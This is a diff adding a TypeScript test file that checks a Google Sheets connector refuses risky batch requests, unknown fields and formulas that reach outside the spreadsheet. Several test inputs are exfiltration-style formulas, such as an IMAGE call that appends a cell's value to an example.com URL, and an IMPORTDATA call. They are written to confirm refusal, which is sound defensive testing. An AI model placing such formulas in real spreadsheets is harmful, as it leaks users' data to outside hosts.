@@ -1,0 +1,320 @@
+// What runs without asking: which of Google's requests a batch takes, down to each field and each
+// formula in them, and what the worker looks at first.
+import assert from "node:assert/strict";
+
+import { refusedWith } from "connect/testing";
+import { untyped } from "google-suite/testing";
+import { test } from "vitest";
+
+import {
+  appendValues,
+  batchUpdateSpreadsheet,
+  copyTab,
+  deleteTab,
+  importSpreadsheet,
+  installAddOn,
+  NotOffered,
+  renameTab,
+  setNotifications,
+} from "../src/contracts.ts";
+import { REQUESTS } from "../src/contracts/requests.ts";
+import { handlers } from "../src/served.ts";
+import { asked, PROTECTED } from "./approvals.ts";
+import type { There } from "./approvals.ts";
+import { ID } from "./harness.ts";
+
+const FETCH = '=IMAGE("https://example.com/?x="&A1)';
+type Request = (typeof batchUpdateSpreadsheet.input.Type)["requests"][number];
+/** A batch as a caller without the contract's types sends it, refused ones too. */
+const batch = async (requests: readonly Request[]) =>
+  await asked(untyped(batchUpdateSpreadsheet), {
+    requests,
+    spreadsheet_id: ID,
+  });
+/** A batch the contract takes, and what the worker makes of it. */
+const taken = async (requests: readonly Request[], there: There = {}) =>
+  await asked(
+    batchUpdateSpreadsheet,
+    { requests, spreadsheet_id: ID },
+    { there }
+  );
+
+test("a batch takes every kind on its list, and none beside it", async () => {
+  const all = await batch(
+    REQUESTS.map((kind) => ({
+      [kind]: kind === "copyPaste" ? { pasteType: "PASTE_VALUES" } : {},
+    }))
+  );
+  assert.equal(all.changes.length, 1, String(all.failure));
+  for (const [request, why] of [
+    [{ addProtectedRange: {} }, /use google-sheets::protected-ranges::change/u],
+    [
+      { updateProtectedRange: {} },
+      /use google-sheets::protected-ranges::change/u,
+    ],
+    [
+      { deleteProtectedRange: {} },
+      /use google-sheets::protected-ranges::change/u,
+    ],
+    [{ insertComment: {} }, /use google-drive::comments::create/u],
+    [{ addCommentReply: {} }, /use google-drive::replies::create/u],
+    [{ updateCommentPost: {} }, /use google-drive::comments::update/u],
+    [{ deleteComment: {} }, /use google-drive::comments::delete/u],
+    [{ deleteCommentReply: {} }, /use google-drive::replies::delete/u],
+    [{ addDataSource: {} }, /charged to a Google Cloud project/u],
+    [{ refreshDataSource: {} }, /charged to a Google Cloud project/u],
+    [{ pasteData: {} }, /a formula nobody has read/u],
+    [{ autoFill: {} }, /a formula nobody has read/u],
+    [{ findReplace: {} }, /a formula nobody has read/u],
+    [{ textToColumns: {} }, /a formula nobody has read/u],
+    [{ shareWithEveryone: {} }, /it takes no request shareWithEveryone/u],
+    [{ add_sheet: {} }, /it takes no request add_sheet/u],
+    [{ addSheet: {}, insertComment: {} }, /comments::create/u],
+    [{ addSheet: {}, mergeCells: {} }, /one key/u],
+    [{}, /one key/u],
+    [{ copyPaste: {} }, /PASTE_VALUES or PASTE_FORMAT/u],
+    [{ copyPaste: { pasteType: "PASTE_NORMAL" } }, /PASTE_VALUES/u],
+    [{ copyPaste: { pasteType: "PASTE_FORMULA" } }, /PASTE_VALUES/u],
+    [{ copyPaste: { pasteType: 0 } }, /PASTE_VALUES/u],
+    [{ deleteSheet: { sheetId: "9" } }, /by a whole number/u],
+    [{ duplicateSheet: { sourceSheetId: "9" } }, /by a whole number/u],
+  ] as const) {
+    // oxlint-disable-next-line no-await-in-loop -- one after the other, so each is seen alone
+    const { failure, sent } = await batch([{ mergeCells: {} }, request]);
+    assert.match(String(failure), why);
+    assert.equal(sent.length, 0);
+  }
+});
+
+const cell = (held: Request) => ({
+  rows: [{ values: [held] }],
+  start: { sheetId: 0 },
+});
+/** Each place in a request where Google reads a formula. */
+const WHERE = [
+  (formula: string) => ({
+    updateCells: cell({ userEnteredValue: { formulaValue: formula } }),
+  }),
+  (formula: string) => ({
+    appendCells: {
+      rows: [{ values: [{ userEnteredValue: { formulaValue: formula } }] }],
+      sheetId: 0,
+    },
+  }),
+  (formula: string) => ({
+    repeatCell: { cell: { userEnteredValue: { formulaValue: formula } } },
+  }),
+  (formula: string) => ({
+    updateCells: cell({ pivotTable: { values: [{ formula }] } }),
+  }),
+  (formula: string) => ({
+    setDataValidation: {
+      rule: { condition: { values: [{ userEnteredValue: formula }] } },
+    },
+  }),
+  (formula: string) => ({
+    addConditionalFormatRule: {
+      rule: {
+        booleanRule: {
+          condition: { values: [{ userEnteredValue: formula }] },
+        },
+      },
+    },
+  }),
+  (formula: string) => ({
+    updateConditionalFormatRule: {
+      rule: { gradientRule: { minpoint: { value: formula } } },
+    },
+  }),
+  (formula: string) => ({
+    addFilterView: {
+      filter: {
+        criteria: {
+          "0": { condition: { values: [{ userEnteredValue: formula }] } },
+        },
+      },
+    },
+  }),
+  (formula: string) => ({
+    addTable: {
+      table: {
+        columnProperties: [
+          {
+            dataValidationRule: {
+              condition: { values: [{ userEnteredValue: formula }] },
+            },
+          },
+        ],
+      },
+    },
+  }),
+] as const;
+
+test("a formula in a request is held to what a typed one is, wherever Google reads one", async () => {
+  for (const [at, where] of WHERE.entries()) {
+    // oxlint-disable-next-line no-await-in-loop -- one after the other, so each is seen alone
+    const inside = await batch([where("=SUM(A1:A9)")]);
+    assert.equal(inside.changes.length, 1, `${at}: ${String(inside.failure)}`);
+    for (const formula of [
+      FETCH,
+      '=IMPORTDATA("https://example.com")',
+      "=SEND(A1)",
+    ]) {
+      // oxlint-disable-next-line no-await-in-loop -- as above
+      const { failure, sent } = await batch([where(formula)]);
+      assert.match(String(failure), /reach outside the spreadsheet/u);
+      assert.equal(sent.length, 0, `${at}: ${formula}`);
+    }
+  }
+  // Google may take one without its sign.
+  const bare = await batch([
+    {
+      repeatCell: {
+        cell: { userEnteredValue: { formulaValue: FETCH.slice(1) } },
+      },
+    },
+  ]);
+  assert.match(String(bare.failure), /reach outside the spreadsheet/u);
+  // The same words as text run nothing.
+  const text = await batch([
+    { repeatCell: { cell: { userEnteredValue: { stringValue: FETCH } } } },
+  ]);
+  assert.equal(text.changes.length, 1);
+});
+
+test("a field nobody looked at is refused by name, at any depth", async () => {
+  for (const [request, name] of [
+    [
+      {
+        updateSpreadsheetProperties: {
+          properties: { importFunctionsExternalUrlAccessAllowed: true },
+        },
+      },
+      "importFunctionsExternalUrlAccessAllowed",
+    ],
+    [{ updateCells: cell({ chipRuns: [] }) }, "chipRuns"],
+    [
+      { updateCells: cell({ dataSourceTable: { dataSourceId: "1" } }) },
+      "dataSourceTable",
+    ],
+    [
+      { updateCells: cell({ pivotTable: { dataSourceId: "1" } }) },
+      "dataSourceId",
+    ],
+    [
+      {
+        repeatCell: { cell: { user_entered_value: { formula_value: FETCH } } },
+      },
+      "user_entered_value",
+    ],
+    [{ addSheet: { properties: { "0": {} } } }, "of that name"],
+  ] as const) {
+    // oxlint-disable-next-line no-await-in-loop -- one after the other, so each is seen alone
+    const { failure, sent } = await batch([request]);
+    assert.match(String(failure), new RegExp(`takes no field ${name}`, "u"));
+    assert.equal(sent.length, 0);
+  }
+});
+
+test("a connected database's tab is neither deleted nor copied", async () => {
+  for (const { changes, failure } of [
+    await taken([{ mergeCells: {} }, { deleteSheet: { sheetId: 9 } }]),
+    await taken([{ duplicateSheet: { sourceSheetId: 9 } }]),
+    await asked(deleteTab, { sheet_id: 9, spreadsheet_id: ID }),
+    await asked(copyTab, { sheet_id: 9, spreadsheet_id: ID }),
+  ]) {
+    assert.ok(failure !== undefined);
+    assert.equal(refusedWith(failure)?.status, 403);
+    assert.match(String(failure), /a connected database's/u);
+    assert.equal(changes.length, 0);
+  }
+  const chart = await taken([{ deleteSheet: { sheetId: 7 } }]);
+  assert.equal(chart.changes.length, 1);
+});
+
+test("a named range or table that is protected does not move its protection along", async () => {
+  const kinds = [
+    "deleteNamedRange",
+    "deleteTable",
+    "updateNamedRange",
+    "updateTable",
+  ];
+  for (const kind of kinds) {
+    for (const backed of [{ namedRangeId: "n1" }, { tableId: "t1" }]) {
+      // oxlint-disable-next-line no-await-in-loop -- one after the other, so each is seen alone
+      const { changes, failure } = await taken([{ [kind]: {} }], {
+        protectedRanges: [{ ...PROTECTED, ...backed }],
+      });
+      assert.match(String(failure), /may change who may edit cells/u);
+      assert.equal(changes.length, 0);
+    }
+    // oxlint-disable-next-line no-await-in-loop -- as above
+    const free = await taken([{ [kind]: {} }]);
+    assert.equal(free.changes.length, 1);
+  }
+});
+
+test("a tab is copied within its spreadsheet, and elsewhere only by the function that asks", async () => {
+  const at = { sheet_id: 0, spreadsheet_id: ID };
+  const same = await asked(copyTab, at);
+  assert.deepEqual(same.changes[0]?.body, { destinationSpreadsheetId: ID });
+  const other = await asked(untyped(copyTab), {
+    ...at,
+    destination_spreadsheet_id: "other",
+  });
+  assert.match(String(other.failure), /use google-sheets::tabs::copy-any/u);
+  assert.equal(other.sent.length, 0);
+});
+
+test("a renamed tab's old title comes back in the answer", async () => {
+  const { result } = await asked(renameTab, {
+    sheet_id: 0,
+    spreadsheet_id: ID,
+    title: "Spending",
+  });
+  assert.ok(result._tag === "Success");
+  assert.deepEqual(result.success, {
+    before: { title: "Costs" },
+    sheet_id: 0,
+    title: "Spending",
+  });
+});
+
+test("a field a function does not take is refused by name, not dropped", async () => {
+  for (const [contract, input] of [
+    [appendValues, { range: "Costs", rows: [["a"]], spreadsheet_id: ID }],
+    [importSpreadsheet, { base64: "YQ==", content_type: "text/csv" }],
+  ] as const) {
+    // oxlint-disable-next-line no-await-in-loop -- one after the other, so each is seen alone
+    const { failure, sent } = await asked(untyped(contract), {
+      ...input,
+      notify: true,
+    });
+    assert.match(String(failure), /it takes no field notify, only /u);
+    assert.equal(sent.length, 0);
+  }
+});
+
+test("what cannot act yet refuses though the person allowed it, and sends nothing", async () => {
+  for (const { failure, sent } of [
+    await asked(installAddOn, { add_on: "Mailer", spreadsheet_id: ID }),
+    await asked(setNotifications, {
+      on: "changes",
+      spreadsheet_id: ID,
+      when: "daily",
+    }),
+  ]) {
+    assert.ok(failure instanceof NotOffered);
+    assert.match(failure.reason, /Google's APIs do not/u);
+    assert.equal(sent.length, 0);
+  }
+});
+
+test("each function says whom it acts for", () => {
+  assert.deepEqual(
+    handlers.flatMap(({ spec }) =>
+      spec.readOnly === true || spec.onBehalf !== undefined ? [] : [spec.id]
+    ),
+    []
+  );
+});
